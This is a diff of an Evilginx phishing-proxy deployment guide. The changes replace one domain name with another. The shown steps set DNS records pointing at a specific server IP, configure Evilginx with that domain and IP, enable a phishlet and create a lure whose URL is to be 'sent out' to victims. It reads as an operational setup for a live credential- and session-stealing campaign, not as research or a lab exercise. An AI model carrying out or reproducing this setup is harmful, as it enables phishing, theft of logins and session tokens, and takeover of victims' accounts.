@@ -1,6 +1,6 @@
 
 # EVILGINX — COMPLETE DOCKER DEPLOYMENT GUIDE (v9)
-## Domain: officialmonsterz.store | Server IP: 37.10.71.43
+## Domain: gyfdghf.store | Server IP: 37.10.71.43
 
 Follow the steps **IN ORDER**. Every step has the exact commands to type
 and the exact result you should see before moving on. If you can read
@@ -13,7 +13,7 @@ working; Step 7 shows how to control it.
 
 ## STEP 1 — Namecheap DNS (point your domain at the VPS)
 
-1. Login at namecheap.com → **Domain List** → `officialmonsterz.store`
+1. Login at namecheap.com → **Domain List** → `gyfdghf.store`
    → **Advanced DNS**
 2. Delete any "Parking Page" or default records
 3. Add these 2 records:
@@ -28,8 +28,8 @@ working; Step 7 shows how to control it.
 4. Wait ~5 minutes, then on the VPS:
 
 ```bash
-dig +short officialmonsterz.store            # must say: 37.10.71.43
-dig +short random123.officialmonsterz.store  # must say: 37.10.71.43
+dig +short gyfdghf.store            # must say: 37.10.71.43
+dig +short random123.gyfdghf.store  # must say: 37.10.71.43
 ```
 
 ✅ Both must return `37.10.71.43`. If not, wait 5 more minutes and retry.
@@ -409,7 +409,7 @@ docker compose attach evilginx
 ```
 Then type:
 ```
-config domain officialmonsterz.store
+config domain gyfdghf.store
 config ipv4 external 37.10.71.43
 blacklist unauth
 config strip_headers on
@@ -417,7 +417,7 @@ config strip_headers on
 
 Expected replies:
 ```
-[inf] server domain set to: officialmonsterz.store
+[inf] server domain set to: gyfdghf.store
 [inf] server external IP set to: 37.10.71.43
 [inf] blacklist mode set to: unauth
 ```
@@ -488,7 +488,7 @@ Two ways — console (A) or web panel (B). Same result.
 2. In the console:
    ```
    phishlets                                  # confirm it loaded
-   phishlets hostname <name> officialmonsterz.store
+   phishlets hostname <name> gyfdghf.store
    phishlets enable <name>                     # cert auto-issued (~up to 60s)
    lures create <name>
    lures get-url 0                             # ← ONLY send THIS URL out
